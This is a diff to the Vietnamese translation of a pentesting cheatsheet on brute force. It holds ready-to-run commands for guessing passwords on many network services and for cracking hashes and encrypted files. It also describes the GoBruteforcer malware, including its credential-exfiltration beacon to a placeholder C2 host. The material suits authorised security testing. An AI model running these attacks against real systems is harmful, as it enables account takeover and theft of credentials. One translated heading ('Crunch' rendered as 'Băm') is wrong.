@@ -1,10 +1,10 @@
-# Brute Force - Bảng tóm tắt
+# <span class="translation-source-anchor" id="brute-force---cheatsheet"></span>Brute Force - Tóm tắt nhanh
 
 {{#include ../banners/hacktricks-training.md}}
 
-## Thông tin xác thực mặc định
+## <span class="translation-source-anchor" id="default-credentials"></span>Thông tin đăng nhập mặc định
 
-**Tìm trên Google** thông tin xác thực mặc định của công nghệ đang được sử dụng hoặc **thử các liên kết sau**:
+**Tìm trên Google** thông tin đăng nhập mặc định của công nghệ đang được sử dụng, hoặc **thử các liên kết này**:
 
 - [**https://github.com/ihebski/DefaultCreds-cheat-sheet**](https://github.com/ihebski/DefaultCreds-cheat-sheet)
 - [**http://www.phenoelit.org/dpl/dpl.html**](http://www.phenoelit.org/dpl/dpl.html)
@@ -19,11 +19,11 @@
 - [**https://many-passwords.github.io/**](https://many-passwords.github.io)
 - [**https://theinfocentric.com/**](https://theinfocentric.com/)
 
-## **Tạo từ điển của riêng bạn**
+## <span class="translation-source-anchor" id="create-your-own-dictionaries"></span>**Tạo từ điển của riêng bạn**
 
-Tìm càng nhiều thông tin về mục tiêu càng tốt và tạo một từ điển tùy chỉnh. Các công cụ có thể hữu ích:
+Tìm hiểu càng nhiều thông tin về mục tiêu càng tốt và tạo từ điển tùy chỉnh. Các công cụ có thể hữu ích:
 
-### Crunch
+### <span class="translation-source-anchor" id="crunch"></span>Băm
 
 ```bash
 crunch 4 6 0123456789ABCDEF -o crunch1.txt #From length 4 to 6 using that alphabet
@@ -36,7 +36,7 @@ crunch 4 4 -f /usr/share/crunch/charset.lst mixalpha # Only length 4 using chars
 crunch 6 8 -t ,@@^^%%
 ```
 
-### Danh sách từ dựa trên website
+### <span class="translation-source-anchor" id="website-based-wordlists"></span>Danh sách từ dựa trên trang web
 
 ```bash
 # Cewl gets words from the victims page
@@ -59,7 +59,7 @@ python3 cupp.py -h
 
 ### [Wister](https://github.com/cycurity/wister)
 
-Một công cụ tạo wordlist, cho phép bạn cung cấp một tập hợp từ và tạo nhiều biến thể từ những từ đó, tạo ra một wordlist độc đáo và phù hợp để sử dụng cho một mục tiêu cụ thể.
+Một công cụ tạo danh sách từ, cho phép bạn cung cấp một tập hợp từ và tạo nhiều biến thể từ những từ đó, tạo thành danh sách từ độc đáo, phù hợp để sử dụng cho một mục tiêu cụ thể.
 
 ```bash
 python3 wister.py -w jane doe 2022 summer madrid 1998 -c 1 2 3 4 5 -o wordlist.lst
@@ -82,7 +82,7 @@ Finished in 0.920s.
 
 ### [pydictor](https://github.com/LandGrey/pydictor)
 
-### Wordlists
+### <span class="translation-source-anchor" id="wordlists"></span>Danh sách từ
 
 - [**https://github.com/danielmiessler/SecLists**](https://github.com/danielmiessler/SecLists)
 - [**https://github.com/Dormidera/WordList-Compendium**](https://github.com/Dormidera/WordList-Compendium)
@@ -95,17 +95,17 @@ Finished in 0.920s.
 - [**https://hashkiller.io/listmanager**](https://hashkiller.io/listmanager)
 - [**https://github.com/Karanxa/Bug-Bounty-Wordlists**](https://github.com/Karanxa/Bug-Bounty-Wordlists)
 
-## Quy trình bruteforcer trên phạm vi Internet (bài học từ các scanner viết bằng Go)
+## <span class="translation-source-anchor" id="internet-wide-bruteforcer-workflow-lessons-from-go-based-scanners"></span>Quy trình dò mật khẩu trên phạm vi Internet (bài học từ các trình quét dựa trên Go)
 
-Các hành vi sau đây được ghi nhận trong quy trình quét của malware GoBruteforcer; các giá trị chính xác tùy theo từng mẫu.<sup>[[1]](#references)</sup>
+Các hành vi sau đây được ghi nhận trong quy trình quét của phần mềm độc hại GoBruteforcer; các giá trị chính xác tùy thuộc vào từng mẫu.<sup>[[1]](#references)</sup>
 
-- Duy trì **worker pool được điều chỉnh theo kiến trúc** (ví dụ: 95 worker đồng thời trên `x86_64/arm64`, 85 trên `i686`, 35 trên `armv5tel` và mặc định là 50 trên các kiến trúc khác), kiểm tra worker đang hoạt động mỗi giây và tạo worker thay thế khi số lượng thấp hơn mục tiêu; mỗi worker xử lý tối đa một IP mục tiêu rồi thoát.
-- Tạo **IPv4 công khai ngẫu nhiên** nhưng loại bỏ các dải rõ ràng không thể định tuyến và một số dải mà operator chủ động tránh: RFC1918, `100.64.0.0/10`, `127.0.0.0/8`, `0.0.0.0/8`, `169.254.0.0/16`, `198.18.0.0/15`, multicast `>=224.0.0.0/4`, các `/8` có mật độ cloud cao (`3/15/16/56`) và các `/8 liên quan đến Bộ Quốc phòng Hoa Kỳ (DoD) (`6/7/11/21/22/26/28/29/30/33/55/214/215`).
-- **Thăm dò cổng dịch vụ** với timeout ngắn (~2s) trước khi thử **đăng nhập cleartext** (FTP/21, MySQL/3306, Postgres/5432, phpMyAdmin qua HTTP/80); nếu không lấy được thông tin xác thực từ C2 thì dùng danh sách thông tin xác thực nhỏ có sẵn.
-- **Exfiltrate các kết quả khớp** qua các HTTP GET beacon nhỏ như `http://<c2>:9090/pst?i=<ip>&c=<svc_code>&u=<user>&p=<pass>&e=<extra>` (mã dịch vụ như `1=PMA`, `2=MySQL`, `3=FTP`, `4=Postgres`), đồng thời dùng lại User-Agent trình duyệt phổ biến để trà trộn.
-- **phpMyAdmin spray** có thể brute-force khoảng 80 đường dẫn có khả năng tồn tại bằng `GET /index.php?lang=en`, phát hiện các dấu hiệu PMA (`pmahomme` theme/`phpmyadmin.css`/`navigation.php`) và phân tích `codemirror.css?v=X.Y.Z` để chọn cách xác thực: các phiên bản `<4.9` chấp nhận tham số GET `pma_username`/`pma_password`; các phiên bản `>=4.9` dùng POST với `server=1`, CSRF `token` và cùng thông tin xác thực.
+- Duy trì **các nhóm worker được điều chỉnh theo kiến trúc** (ví dụ: 95 worker chạy đồng thời trên `x86_64/arm64`, 85 trên `i686`, 35 trên `armv5tel` và mặc định là 50 trên các kiến trúc khác), kiểm tra số worker đang hoạt động mỗi giây và tạo worker thay thế khi số lượng thấp hơn mục tiêu; mỗi worker xử lý tối đa một IP mục tiêu rồi thoát.
+- Tạo **địa chỉ IPv4 công cộng ngẫu nhiên** , nhưng loại bỏ các dải rõ ràng không thể định tuyến và một số dải mà người vận hành chủ động tránh: RFC1918, `100.64.0.0/10`, `127.0.0.0/8`, `0.0.0.0/8`, `169.254.0.0/16`, `198.18.0.0/15`, dải multicast `>=224.0.0.0/4`, các dải `/8` tập trung nhiều dịch vụ đám mây (`3/15/16/56`) và các dải `/8` liên quan đến Bộ Quốc phòng Hoa Kỳ (`6/7/11/21/22/26/28/29/30/33/55/214/215`).
+- **Thăm dò cổng dịch vụ** với thời gian chờ ngắn (~2 giây) trước khi thử **đăng nhập bằng văn bản thuần** (FTP/21, MySQL/3306, Postgres/5432, phpMyAdmin qua HTTP/80); nếu không lấy được thông tin đăng nhập từ C2 thì dùng **danh sách thông tin đăng nhập tích hợp nhỏ** .
+- **Đưa các kết quả tìm được ra ngoài** qua các beacon HTTP GET nhỏ, chẳng hạn `http://<c2>:9090/pst?i=<ip>&c=<svc_code>&u=<user>&p=<pass>&e=<extra>` (mã dịch vụ như `1=PMA`, `2=MySQL`, `3=FTP`, `4=Postgres`), đồng thời dùng lại User-Agent phổ biến của trình duyệt để hòa lẫn vào lưu lượng thông thường.
+- **Phun mật khẩu vào phpMyAdmin** có thể dò khoảng 80 đường dẫn có khả năng tồn tại bằng `GET /index.php?lang=en`, phát hiện các dấu hiệu PMA (`pmahomme`/`phpmyadmin.css`/`navigation.php`) và phân tích `codemirror.css?v=X.Y.Z` để chọn cách xác thực: phiên bản `<4.9` chấp nhận các tham số GET `pma_username`/`pma_password`; phiên bản `>=4.9` dùng POST với `server=1`, CSRF `token` và cùng thông tin đăng nhập đó.
 
-## Dịch vụ
+## <span class="translation-source-anchor" id="services"></span>Dịch vụ
 
 Sắp xếp theo thứ tự bảng chữ cái của tên dịch vụ.
 
@@ -127,7 +127,7 @@ msf> run
 nmap --script ajp-brute -p 8009 <IP>
 ```
 
-### AMQP (ActiveMQ, RabbitMQ, Qpid, JORAM và Solace)
+### <span class="translation-source-anchor" id="amqp-activemq-rabbitmq-qpid-joram-and-solace"></span>AMQP (ActiveMQ, RabbitMQ, Qpid, JORAM và Solace)
 
 ```bash
 legba amqp --target localhost:5672 --username admin --password data/passwords.txt [--amql-ssl]
@@ -143,7 +143,7 @@ legba scylla --username cassandra --password wordlists/passwords.txt --target lo
 
 ### ClickHouse
 
-[bruter](https://github.com/vflame6/bruter)
+[công cụ tấn công vét cạn](https://github.com/vflame6/bruter)
 
 ```bash
 bruter clickhouse -u default -p passwords.txt localhost:9000
@@ -177,11 +177,11 @@ medusa -u root -P 500-worst-passwords.txt -h <IP> -M ftp
 legba ftp --username admin --password wordlists/passwords.txt --target localhost:21
 ```
 
-### Brute force HTTP tổng quát
+### <span class="translation-source-anchor" id="http-generic-brute"></span>Brute force HTTP tổng quát
 
 #### [**WFuzz**](../pentesting-web/web-tool-wfuzz.md)
 
-### HTTP Basic Auth
+### <span class="translation-source-anchor" id="http-basic-auth"></span>Xác thực HTTP Basic
 
 ```bash
 hydra -L /usr/share/brutex/wordlists/simple-users.txt -P /usr/share/brutex/wordlists/password.lst sizzle.htb.local http-get /certsrv/
@@ -197,16 +197,16 @@ legba http.ntlm1 --domain example.org --workstation client --username admin --pa
 legba http.ntlm2 --domain example.org --workstation client --username admin --password wordlists/passwords.txt --target https://localhost:8888/
 ```
 
-### HTTP - Biểu mẫu POST
+### <span class="translation-source-anchor" id="http---post-form"></span>HTTP - Biểu mẫu POST
 
 ```bash
 hydra -L /usr/share/brutex/wordlists/simple-users.txt -P /usr/share/brutex/wordlists/password.lst domain.htb  http-post-form "/path/index.php:name=^USER^&password=^PASS^&enter=Sign+in:Login name or password is incorrect" -V
 # Use https-post-form mode for https
 ```
 
-Với http**s**, bạn phải đổi từ "http-post-form" thành "**https-post-form"
+Với http**s** , bạn phải đổi từ "http-post-form" thành "**https-post-form"**
 
-### **HTTP - CMS --** (W)ordpress, (J)oomla hoặc (D)rupal hoặc (M)oodle
+### <span class="translation-source-anchor" id="http---cms----wordpress-joomla-or-drupal-or-moodle"></span>**HTTP - CMS --** (W)ordpress, (J)oomla hoặc (D)rupal hoặc (M)oodle
 
 ```bash
 cmsmap -f W/J/D/M -u a -p a https://wordpress.com
@@ -345,13 +345,13 @@ nmap --script oracle-brute -p 1521 --script-args oracle-brute.sid=<SID> <IP>
 legba oracle --target localhost:1521 --oracle-database SYSTEM --username admin --password data/passwords.txt
 ```
 
-Để sử dụng **oracle_login** với **patator**, bạn cần **cài đặt**:
+Để sử dụng **oracle_login** với **patator** , bạn cần **cài đặt**:
 
 ```bash
 pip3 install cx_Oracle --upgrade
 ```
 
-[Brute force hash OracleSQL ngoại tuyến](https://github.com/carlospolop/hacktricks/blob/master/network-services-pentesting/1521-1522-1529-pentesting-oracle-listener/remote-stealth-pass-brute-force.md#outer-perimeter-remote-stealth-pass-brute-force) (**versions 11.1.0.6, 11.1.0.7, 11.2.0.1, 11.2.0.2,** và **11.2.0.3**):
+[Bẻ khóa vét cạn ngoại tuyến hàm băm OracleSQL](https://github.com/carlospolop/hacktricks/blob/master/network-services-pentesting/1521-1522-1529-pentesting-oracle-listener/remote-stealth-pass-brute-force.md#outer-perimeter-remote-stealth-pass-brute-force) (**các phiên bản 11.1.0.6, 11.1.0.7, 11.2.0.1, 11.2.0.2,** và **11.2.0.3**):
 
 ```bash
  nmap -p1521 --script oracle-brute-stealth --script-args oracle-brute-stealth.sid=DB11g -n 10.11.21.30
@@ -384,7 +384,7 @@ legba pgsql --username admin --password wordlists/passwords.txt --target localho
 
 ### PPTP
 
-Bạn có thể tải gói `.deb` để cài đặt tại [https://http.kali.org/pool/main/t/thc-pptp-bruter/](https://http.kali.org/pool/main/t/thc-pptp-bruter/)
+Bạn có thể tải gói `.deb` để cài đặt từ [https://http.kali.org/pool/main/t/thc-pptp-bruter/](https://http.kali.org/pool/main/t/thc-pptp-bruter/)
 
 ```bash
 sudo dpkg -i thc-pptp-bruter*.deb #Install the package
@@ -410,7 +410,7 @@ legba redis --target localhost:6379 --username admin --password data/passwords.t
 
 ### Rexec
 
-Để tìm hiểu về cách hoạt động của dịch vụ Rexec xác thực bằng mật khẩu, xem [Pentesting Rexec (512/TCP)](../network-services-pentesting/512-pentesting-rexec.md).
+Để biết cách dịch vụ Rexec xác thực bằng mật khẩu hoạt động, xem [Kiểm thử xâm nhập Rexec (512/TCP)](../network-services-pentesting/512-pentesting-rexec.md).
 
 ```bash
 hydra -l <username> -P <password_file> rexec://<Victim-IP> -v -V
@@ -418,7 +418,7 @@ hydra -l <username> -P <password_file> rexec://<Victim-IP> -v -V
 
 ### Rlogin
 
-Để biết về xác thực máy chủ đáng tin cậy và quyền truy cập terminal, xem [Pentesting Rlogin (513/TCP)](../network-services-pentesting/pentesting-rlogin.md#rlogin-513tcp).
+Để biết về xác thực bằng máy chủ đáng tin cậy và quyền truy cập thiết bị đầu cuối, xem [Kiểm thử xâm nhập Rlogin (513/TCP)](../network-services-pentesting/pentesting-rlogin.md#rlogin-513tcp).
 
 ```bash
 hydra -l <username> -P <password_file> rlogin://<Victim-IP> -v -V
@@ -426,7 +426,7 @@ hydra -l <username> -P <password_file> rlogin://<Victim-IP> -v -V
 
 ### Rsh
 
-Để tìm hiểu về xác thực trusted-host và các lệnh từ xa, xem [Pentesting Rsh (514/TCP)](../network-services-pentesting/pentesting-rlogin.md#rsh-514tcp).
+Để biết về xác thực bằng máy chủ đáng tin cậy và các lệnh từ xa, xem [Kiểm thử xâm nhập Rsh (514/TCP)](../network-services-pentesting/pentesting-rlogin.md#rsh-514tcp).
 
 ```bash
 hydra -L <Username_list> rsh://<Victim_IP> -v -V
@@ -494,7 +494,7 @@ legba socks5 --target localhost:1080 --username admin --password data/passwords.
 legba socks5 --target localhost:1080 --username admin --password data/passwords.txt --socks5-address 'internal.company.com' --socks5-port 8080
 ```
 
-### SQL Server
+### <span class="translation-source-anchor" id="sql-server"></span>Máy chủ SQL
 
 ```bash
 #Use the NetBIOS name of the machine as domain
@@ -517,13 +517,13 @@ legba ssh --username admin --password wordlists/passwords.txt --target localhost
 legba ssh --username admin --password '@/some/path/*' --ssh-auth-mode key --target localhost:22
 ```
 
-#### SSH key yếu / PRNG có thể dự đoán của Debian
+#### <span class="translation-source-anchor" id="weak-ssh-keys--debian-predictable-prng"></span>Khóa SSH yếu / PRNG dự đoán được của Debian
 
-Một số hệ thống có lỗi đã biết trong seed ngẫu nhiên được dùng để tạo vật liệu mật mã. Điều này có thể khiến keyspace giảm đáng kể, cho phép brute-force bằng các công cụ như [snowdroppe/ssh-keybrute](https://github.com/snowdroppe/ssh-keybrute). Các bộ khóa yếu được tạo sẵn cũng có sẵn, chẳng hạn như [g0tmi1k/debian-ssh](https://github.com/g0tmi1k/debian-ssh).
+Một số hệ thống có các lỗ hổng đã biết trong giá trị khởi tạo ngẫu nhiên dùng để tạo vật liệu mật mã. Điều này có thể khiến không gian khóa bị thu hẹp đáng kể, cho phép dò vét cạn bằng các công cụ như [snowdroppe/ssh-keybrute](https://github.com/snowdroppe/ssh-keybrute). Các bộ khóa yếu được tạo sẵn cũng có sẵn, chẳng hạn như [g0tmi1k/debian-ssh](https://github.com/g0tmi1k/debian-ssh).
 
-### STOMP (ActiveMQ, RabbitMQ, HornetQ and OpenMQ)
+### <span class="translation-source-anchor" id="stomp-activemq-rabbitmq-hornetq-and-openmq"></span>STOMP (ActiveMQ, RabbitMQ, HornetQ và OpenMQ)
 
-Giao thức văn bản STOMP là một giao thức nhắn tin được sử dụng rộng rãi, **cho phép giao tiếp và tương tác liền mạch với các dịch vụ hàng đợi thông điệp phổ biến** như RabbitMQ, ActiveMQ, HornetQ và OpenMQ. Giao thức này cung cấp một phương thức trao đổi thông điệp và thực hiện nhiều thao tác nhắn tin hiệu quả theo chuẩn chung.
+Giao thức văn bản STOMP là một giao thức nhắn tin được sử dụng rộng rãi, **cho phép giao tiếp và tương tác liền mạch với các dịch vụ hàng đợi thông điệp phổ biến** như RabbitMQ, ActiveMQ, HornetQ và OpenMQ. Giao thức này cung cấp một cách tiếp cận tiêu chuẩn hóa và hiệu quả để trao đổi thông điệp và thực hiện nhiều hoạt động nhắn tin khác nhau.
 
 ```bash
 legba stomp --target localhost:61613 --username admin --password data/passwords.txt
@@ -570,23 +570,23 @@ crackmapexec winrm <IP> -d <Domain Name> -u usernames.txt -p passwords.txt
 ```
 
 
-## Cục bộ
+## <span class="translation-source-anchor" id="local"></span>Cục bộ
 
-### Cơ sở dữ liệu bẻ khóa trực tuyến
+### <span class="translation-source-anchor" id="online-cracking-databases"></span>Cơ sở dữ liệu trực tuyến về bẻ khóa
 
-- [~~http://hashtoolkit.com/reverse-hash?~~](http://hashtoolkit.com/reverse-hash?) (MD5 & SHA1)
-- [https://shuck.sh/get-shucking.php](https://shuck.sh/get-shucking.php) (MSCHAPv2/PPTP-VPN/NetNTLMv1 có hoặc không có ESS/SSP và với giá trị bất kỳ của challenge)
-- [https://www.onlinehashcrack.com/](https://www.onlinehashcrack.com) (Hashes, bản capture WPA2 và các tệp lưu trữ MSOffice, ZIP, PDF...)
-- [https://crackstation.net/](https://crackstation.net) (Hashes)
+- [~~http://hashtoolkit.com/reverse-hash?~~](http://hashtoolkit.com/reverse-hash?) (MD5 và SHA1)
+- [https://shuck.sh/get-shucking.php](https://shuck.sh/get-shucking.php) (MSCHAPv2/PPTP-VPN/NetNTLMv1 có hoặc không có ESS/SSP và với mọi giá trị challenge)
+- [https://www.onlinehashcrack.com/](https://www.onlinehashcrack.com) (Hash, bản chụp WPA2 và tệp lưu trữ MSOffice, ZIP, PDF...)
+- [https://crackstation.net/](https://crackstation.net) (Hash)
 - [https://md5decrypt.net/](https://md5decrypt.net) (MD5)
-- [https://gpuhash.me/](https://gpuhash.me) (Hashes và hash của tệp)
-- [https://hashes.org/search.php](https://hashes.org/search.php) (Hashes)
-- [https://www.cmd5.org/](https://www.cmd5.org) (Hashes)
+- [https://gpuhash.me/](https://gpuhash.me) (Hash và hash tệp)
+- [https://hashes.org/search.php](https://hashes.org/search.php) (Hash)
+- [https://www.cmd5.org/](https://www.cmd5.org) (Hash)
 - [https://hashkiller.co.uk/Cracker](https://hashkiller.co.uk/Cracker) (MD5, NTLM, SHA1, MySQL5, SHA256, SHA512)
 - [https://www.md5online.org/md5-decrypt.html](https://www.md5online.org/md5-decrypt.html) (MD5)
 - [http://reverse-hash-lookup.online-domain-tools.com/](http://reverse-hash-lookup.online-domain-tools.com)
 
-Hãy xem thử trang này trước khi cố brute force một Hash.
+Hãy xem phần này trước khi thử vét cạn một hàm băm.
 
 ### ZIP
 
@@ -606,9 +606,9 @@ hashcat.exe -m 13600 -a 0 .\hashzip.txt .\wordlists\rockyou.txt
 .\hashcat.exe -m 13600 -i -a 0 .\hashzip.txt #Incremental attack
 ```
 
-#### Tấn công ZIP với bản rõ đã biết
+#### <span class="translation-source-anchor" id="known-plaintext-zip-attack"></span>Tấn công ZIP với bản rõ đã biết
 
-Dùng [`bkcrack`](https://github.com/kimci86/bkcrack) với các entry **ZipCrypto** khi bạn biết ít nhất 12 byte của stream trước khi mã hóa, trong đó có 8 byte liên tiếp. Một entry được lưu trữ sẽ để lộ các byte gốc của tệp dưới dạng stream đó. Với entry DEFLATE, chỉ biết tệp gốc là chưa đủ: cuộc tấn công cần các byte đã nén tương ứng, vốn phụ thuộc vào bộ nén và các thiết lập. `bkcrack` khôi phục các khóa nội bộ; việc khôi phục mật khẩu gốc là tùy chọn.<sup>[[16]](#references)[[17]](#references)</sup> Xem [ZIP tricks](../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/zips-tricks.md) để phân tích cấu trúc ZIP ban đầu.
+Dùng [`bkcrack`](https://github.com/kimci86/bkcrack) với các mục **ZipCrypto** khi bạn biết ít nhất 12 byte của luồng trước khi mã hóa, trong đó có 8 byte liên tiếp. Một mục được lưu trữ sẽ để lộ các byte tệp gốc dưới dạng luồng đó. Đối với mục DEFLATE, chỉ biết tệp gốc là chưa đủ: cuộc tấn công cần các byte đã nén tương ứng, vốn phụ thuộc vào bộ nén và các thiết lập. `bkcrack` khôi phục các khóa nội bộ; khôi phục mật khẩu gốc là tùy chọn.<sup>[[16]](#references)[[17]](#references)</sup> Xem [thủ thuật ZIP](../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/zips-tricks.md) để phân loại cấu trúc ZIP.
 
 ```bash
 bkcrack -L encrypted.zip  # identify ZipCrypto and Store/Deflate entries
@@ -644,9 +644,9 @@ sudo apt-get install qpdf
 qpdf --password=<PASSWORD> --decrypt encrypted.pdf plaintext.pdf
 ```
 
-### Mật khẩu Owner của PDF
+### <span class="translation-source-anchor" id="pdf-owner-password"></span>Mật khẩu chủ sở hữu PDF
 
-Để crack mật khẩu Owner của PDF, hãy xem bài này: [https://blog.didierstevens.com/2022/06/27/quickpost-cracking-pdf-owner-passwords/](https://blog.didierstevens.com/2022/06/27/quickpost-cracking-pdf-owner-passwords/)
+Để bẻ khóa mật khẩu chủ sở hữu PDF, hãy xem: [https://blog.didierstevens.com/2022/06/27/quickpost-cracking-pdf-owner-passwords/](https://blog.didierstevens.com/2022/06/27/quickpost-cracking-pdf-owner-passwords/)
 
 ### JWT
 
@@ -662,7 +662,7 @@ python jwt2john.py eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJkYXRhIjoie1widXNlcm5h
 john jwt.john #It does not work with Kali-John
 ```
 
-### NTLM cracking
+### <span class="translation-source-anchor" id="ntlm-cracking"></span>Bẻ khóa NTLM
 
 ```bash
 Format:USUARIO:ID:HASH_LM:HASH_NT:::
@@ -670,7 +670,7 @@ john --wordlist=/usr/share/wordlists/rockyou.txt --format=NT file_NTLM.hashes
 hashcat -a 0 -m 1000 --username file_NTLM.hashes /usr/share/wordlists/rockyou.txt --potfile-path salida_NT.pot
 ```
 
-### Keepass
+### KeePass
 
 ```bash
 sudo apt-get install -y kpcli #Install keepass tools like keepass2john
@@ -680,7 +680,7 @@ keepass2john -k <file-password> file.kdbx > hash # The keepass is also using a f
 john --wordlist=/usr/share/wordlists/rockyou.txt hash
 ```
 
-### Keberoasting
+### <span class="translation-source-anchor" id="keberoasting"></span>Tấn công Keberoasting
 
 ```bash
 john --format=krb5tgs --wordlist=passwords_kerb.txt hashes.kerberoast
@@ -688,9 +688,9 @@ hashcat -m 13100 --force -a 0 hashes.kerberoast passwords_kerb.txt
 ./tgsrepcrack.py wordlist.txt 1-MSSQLSvc~sql01.medin.local~1433-MYDOMAIN.LOCAL.kirbi
 ```
 
-### Lucks image
+### <span class="translation-source-anchor" id="lucks-image"></span>Ảnh LUKS
 
-#### Phương pháp 1
+#### <span class="translation-source-anchor" id="method-1"></span>Phương pháp 1
 
 Cài đặt: [https://github.com/glv2/bruteforce-luks](https://github.com/glv2/bruteforce-luks)
 
@@ -701,7 +701,7 @@ ls /dev/mapper/ #You should find here the image mylucksopen
 mount /dev/mapper/mylucksopen /mnt
 ```
 
-#### Phương pháp 2
+#### <span class="translation-source-anchor" id="method-2"></span>Phương pháp 2
 
 ```bash
 cryptsetup luksDump backup.img #Check that the payload offset is set to 4096
@@ -712,9 +712,9 @@ ls /dev/mapper/ #You should find here the image mylucksopen
 mount /dev/mapper/mylucksopen /mnt
 ```
 
-Một hướng dẫn BF Luks khác: [http://blog.dclabs.com.br/2020/03/bruteforcing-linux-disk-encription-luks.html?m=1](http://blog.dclabs.com.br/2020/03/bruteforcing-linux-disk-encription-luks.html?m=1)
+Một hướng dẫn khác về vét cạn LUKS: [http://blog.dclabs.com.br/2020/03/bruteforcing-linux-disk-encription-luks.html?m=1](http://blog.dclabs.com.br/2020/03/bruteforcing-linux-disk-encription-luks.html?m=1)
 
-### Mysql
+### MySQL
 
 ```bash
 #John hash format
@@ -722,7 +722,7 @@ Một hướng dẫn BF Luks khác: [http://blog.dclabs.com.br/2020/03/bruteforc
 dbuser:$mysqlna$112233445566778899aabbccddeeff1122334455*73def07da6fba5dcc1b19c918dbd998e0d1f3f9d
 ```
 
-### Khóa riêng tư PGP/GPG
+### <span class="translation-source-anchor" id="pgpgpg-private-key"></span>Khóa riêng PGP/GPG
 
 ```bash
 gpg2john private_pgp.key #This will generate the hash and save it in a file
@@ -733,16 +733,16 @@ john --wordlist=/usr/share/wordlists/rockyou.txt ./hash
 
 <figure><img src="../images/image (663).png" alt=""><figcaption></figcaption></figure>
 
-### Master Key DPAPI
+### <span class="translation-source-anchor" id="dpapi-master-key"></span>Khóa chính DPAPI
 
-Dùng [https://github.com/openwall/john/blob/bleeding-jumbo/run/DPAPImk2john.py](https://github.com/openwall/john/blob/bleeding-jumbo/run/DPAPImk2john.py), sau đó dùng john
+Dùng [https://github.com/openwall/john/blob/bleeding-jumbo/run/DPAPImk2john.py](https://github.com/openwall/john/blob/bleeding-jumbo/run/DPAPImk2john.py) rồi dùng john
 
-### Cột được bảo vệ bằng mật khẩu trong Open Office
+### <span class="translation-source-anchor" id="open-office-pwd-protected-column"></span>Cột được bảo vệ bằng mật khẩu trong Open Office
 
-Nếu bạn có một tệp xlsx chứa cột được bảo vệ bằng mật khẩu, bạn có thể bỏ bảo vệ cột đó:
+Nếu bạn có tệp xlsx với một cột được bảo vệ bằng mật khẩu, bạn có thể bỏ bảo vệ như sau:
 
-- **Tải tệp lên Google Drive** để mật khẩu được tự động gỡ bỏ
-- Để **gỡ bỏ** thủ công:
+- **Tải tệp lên Google Drive** và mật khẩu sẽ tự động được gỡ bỏ
+- Để **gỡ bỏ** theo cách **thủ công**:
 
 ```bash
 unzip file.xlsx
@@ -753,7 +753,7 @@ hashValue="hFq32ZstMEekuneGzHEfxeBZh3hnmO9nvv8qVHV8Ux+t+39/22E3pfr8aSuXISfrRV9UV
 zip -r file.xls .
 ```
 
-### Chứng chỉ PFX
+### <span class="translation-source-anchor" id="pfx-certificates"></span>Chứng chỉ PFX
 
 ```bash
 # From https://github.com/Ridter/p12tool
@@ -762,35 +762,35 @@ zip -r file.xls .
 crackpkcs12 -d /usr/share/wordlists/rockyou.txt ./cert.pfx
 ```
 
-## Công cụ
+## <span class="translation-source-anchor" id="tools"></span>Công cụ
 
-**Ví dụ về hash:** [https://openwall.info/wiki/john/sample-hashes](https://openwall.info/wiki/john/sample-hashes)
+**Ví dụ về hàm băm:** [https://openwall.info/wiki/john/sample-hashes](https://openwall.info/wiki/john/sample-hashes)
 
-### Hash-identifier
+### <span class="translation-source-anchor" id="hash-identifier"></span>Công cụ nhận diện hàm băm
 
 ```bash
 hash-identifier
 > <HASH>
 ```
 
-### Wordlists
+### <span class="translation-source-anchor" id="wordlists-1"></span>Danh sách từ
 
 - **Rockyou**
 - [**Probable-Wordlists**](https://github.com/berzerk0/Probable-Wordlists)
 - [**Kaonashi**](https://github.com/kaonashi-passwords/Kaonashi/tree/master/wordlists)
-- [**Seclists - Passwords**](https://github.com/danielmiessler/SecLists/tree/master/Passwords)
+- [**Seclists - Mật khẩu**](https://github.com/danielmiessler/SecLists/tree/master/Passwords)
 
-### **Công cụ tạo Wordlist**
+### <span class="translation-source-anchor" id="wordlist-generation-tools"></span>**Công cụ tạo danh sách từ**
 
-- [**kwprocessor**](https://github.com/hashcat/kwprocessor)**:** Công cụ tạo chuỗi gõ theo đường đi trên bàn phím nâng cao, cho phép cấu hình các ký tự cơ sở, keymap và đường đi.
+- [**kwprocessor**](https://github.com/hashcat/kwprocessor)**:** Công cụ tạo chuỗi phím nâng cao với các ký tự cơ sở, sơ đồ bàn phím và lộ trình có thể cấu hình.
 
 ```bash
 kwp64.exe basechars\custom.base keymaps\uk.keymap routes\2-to-10-max-3-direction-changes.route -o D:\Tools\keywalk.txt
 ```
 
-### John mutation
+### <span class="translation-source-anchor" id="john-mutation"></span>Biến đổi bằng John
 
-Đọc _**/etc/john/john.conf**_ và cấu hình nó.
+Đọc _**/etc/john/john.conf**_ và cấu hình nó
 
 ```bash
 john --wordlist=words.txt --rules --stdout > w_mutated.txt
@@ -799,21 +799,21 @@ john --wordlist=words.txt --rules=all --stdout > w_mutated.txt #Apply all rules
 
 ### Hashcat
 
-#### Các kiểu tấn công của Hashcat
+#### <span class="translation-source-anchor" id="hashcat-attacks"></span>Các kiểu tấn công của Hashcat
 
-- **Wordlist attack** (`-a 0`) với rules
+- **Tấn công bằng danh sách từ** (`-a 0`) với các quy tắc
 
-**Hashcat** đã có sẵn một **thư mục chứa rules**, nhưng bạn có thể tìm thấy [**các rules thú vị khác tại đây**](https://github.com/kaonashi-passwords/Kaonashi/tree/master/rules).
+**Hashcat** đã có sẵn một **thư mục chứa các quy tắc** , nhưng bạn có thể tìm thấy [**các quy tắc thú vị khác tại đây**](https://github.com/kaonashi-passwords/Kaonashi/tree/master/rules).
 
 ```
 hashcat.exe -a 0 -m 1000 C:\Temp\ntlm.txt .\rockyou.txt -r rules\best64.rule
 ```
 
-#### Giải thích và lập hồ sơ các tệp rule
+#### <span class="translation-source-anchor" id="explain-and-profile-rule-files"></span>Giải thích và phân tích các tệp quy tắc
 
-Rule của Hashcat thực thi các opcode từ trái sang phải. Điều này dễ bị đọc nhầm khi các thao tác tác động tại vị trí 0: `^e ^h ^t` thêm `e`, rồi `h`, rồi `t` vào đầu chuỗi, do đó biến `password` thành `thepassword`. Các phép thay thế so sánh byte có phân biệt chữ hoa chữ thường, vì vậy rule như `sa@` sẽ không làm gì với chữ `A` viết hoa. Hãy kiểm tra các rule chưa quen thuộc với những từ gốc đại diện có chữ thường, chữ hoa và kiểu chữ hỗn hợp trước khi tốn thời gian GPU.<sup>[[6]](#references)[[9]](#references)</sup>
